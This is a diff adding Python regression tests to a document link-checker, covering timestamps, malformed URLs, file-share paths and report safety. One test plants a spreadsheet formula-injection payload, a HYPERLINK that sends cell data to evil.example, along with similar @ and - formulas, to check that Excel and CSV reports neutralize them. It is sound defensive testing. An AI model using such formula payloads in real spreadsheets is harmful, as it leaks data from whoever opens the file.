@@ -1,5 +1,6 @@
 """Regression tests for lost fixes, offline scans, linked documents, JavaScript pages and private addresses.
 No network needed.   Run:  python -m pytest -q"""
+import datetime as dt
 import sys
 from pathlib import Path
 
@@ -253,6 +254,8 @@ def test_replace_and_undo(tmp_path):
     assert "https://new/it" in it.read_text()                               # the other file is still fixed
     log = (run / "replace_log.csv").read_text()
     assert log.count("replace,") == 2 and log.count("undo,") == 1
+    at = dt.datetime.fromisoformat(overview(run)[0]["replaced_at"])         # readable from another time zone as well
+    assert at.utcoffset() is not None and abs(dt.datetime.now(dt.timezone.utc) - at) < dt.timedelta(minutes=5)
 
 
 def test_replace_skips_a_file_edited_after_the_scan(tmp_path):
@@ -401,6 +404,27 @@ def test_two_spellings_of_the_same_file_are_one_link(tmp_path):
     assert list(st["results"]) == ["file:form.md"] and st["counts"]["file:form.md"] == 2
 
 
+def test_one_strange_address_does_not_stop_the_scan(tmp_path, monkeypatch):
+    from pipeline import check, runner
+    docs = tmp_path / "docs"
+    docs.mkdir()
+    (docs / "a.md").write_text("[x](http://[bad) [p](https://a.example:99999/x) [q](http://a.example:abc/) [ok](b.md) [z](c.md)")
+    (docs / "b.md").write_text("nothing")
+    real = check.classify
+
+    def classify(ck, key, url, *a, **k):
+        if url == "c.md":
+            raise RuntimeError("a bug")
+        return real(ck, key, url, *a, **k)
+    monkeypatch.setattr(runner, "classify", classify)
+    run = runner.Run("r", docs, tmp_path / "runs", dict(use_wayback=False, private=True, check_network=False))
+    run._run()
+    assert "error" not in run.state
+    assert {r["url"]: r["label"] for r in run.state["results"].values()} == {
+        "http://[bad": "INVALID_URL", "https://a.example:99999/x": "INVALID_URL", "http://a.example:abc/": "INVALID_URL",
+        "b.md": "OK", "c.md": "NOT_CHECKED"}
+
+
 # ---------------------------------------------------------------- same-name files, network shares
 
 def test_several_files_with_the_same_name_is_never_auto(tmp_path):
@@ -427,3 +451,46 @@ def test_network_share_links_are_not_opened_on_a_shared_server(monkeypatch):
     assert opened == []
     ok = Checker(use_wayback=False, check_network=False, guard=AddressGuard(share_hosts=["files01"]))
     assert classify(ok, r"\\files01\docs\x.docx", r"\\files01\docs\x.docx", "local_file").label == "LOCAL_MISSING"
+
+
+@pytest.mark.parametrize("url, path, host", [
+    ("file:///D:/a%20b.docx", "D:/a b.docx", ""), ("file://localhost/D:/x", "D:/x", ""), ("file:///home/x", "/home/x", ""),
+    ("file://files01/docs/x", "//files01/docs/x", "files01"), ("file:////files01/docs/x", "//files01/docs/x", "files01"),
+    ("file://///files01/docs/x", "//files01/docs/x", "files01"), ("%5C%5Cfiles01%5Cdocs", r"\\files01\docs", "files01"),
+    (r"file:///\\files01\docs", r"//files01\docs", "files01"), (r"/\files01\docs", r"/\files01\docs", "files01"),
+    ("../a%20b.docx", "../a b.docx", ""), ("sub/a.docx", "sub/a.docx", "")])
+def test_every_way_to_write_a_file_link(url, path, host):
+    assert (checkmod.local_path(url), checkmod.share_host(url)) == (path, host)
+
+
+def test_a_web_address_without_its_scheme_is_not_a_missing_file():
+    from pipeline.extract import Document, make_occ
+
+    def link(doc, raw):
+        o = make_occ(Document(path=doc, name=doc, doc_type=""), "", raw, "", "", "", True)
+        return o.link_type, o.url, o.key
+    web = ("web", "https://cdn.example.com/a", "https://cdn.example.com/a")
+    assert link("page.html", "//cdn.example.com/a") == link("notes.md", "//cdn.example.com/a") == web
+    for doc, raw in (("page.html", "//files01/docs/x.docx"), ("plan.docx", "//files01.corp.example/docs/x.docx")):
+        assert link(doc, raw) == ("local_file", raw, raw)          # Windows file servers
+
+
+def test_a_document_cannot_plant_a_formula_in_the_reports(tmp_path):
+    """Whoever writes a document must not be able to run something in the Excel of the person who opens the report."""
+    import csv
+    from openpyxl import load_workbook
+    from pipeline.runner import Run
+    docs = tmp_path / "docs"
+    docs.mkdir()
+    (docs / "a.md").write_text('[x](=HYPERLINK("http://evil.example/?"&A1) [y](<@SUM(1+1)|calc>) [z](<-1+1>)\n', encoding="utf-8")
+    r = Run("r1", docs, tmp_path / "runs", {"check_network": False})
+    r._run()
+    book = load_workbook(r.dir / "link_report.xlsx")
+    assert {ws.title: [c.data_type for row in ws.iter_rows(min_row=2) for c in row if str(c.value).startswith("=")]
+            for ws in book} == {"All links": ["s"], "Review": ["s"]}
+    r.apply([{"key": k, "url": "https://new.example/form"} for k in r.state["remedies"]], reviewer="=1+1")
+    for name in ("all_links.csv", "change_log.csv"):
+        with open(r.dir / name, encoding="utf-8", newline="") as f:
+            cells = [c for row in csv.reader(f) for c in row]
+        assert "'=HYPERLINK(\"http://evil.example/?\"&A1" in cells
+        assert not [c for c in cells if c.startswith(("=", "+", "-", "@"))]
